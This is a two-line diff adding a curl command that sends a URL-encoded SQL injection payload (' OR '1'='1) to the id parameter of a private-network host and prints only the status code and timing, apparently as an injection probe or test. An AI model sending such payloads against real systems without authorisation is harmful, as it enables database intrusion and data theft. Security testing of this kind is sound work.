@@ -1,0 +1,2 @@
+curl -s -o /dev/null -w '%{http_code} %{time_total}\n' --max-time 5 \
+  "http://10.20.32.80:8080/?id=1%27%20OR%20%271%27=%271"
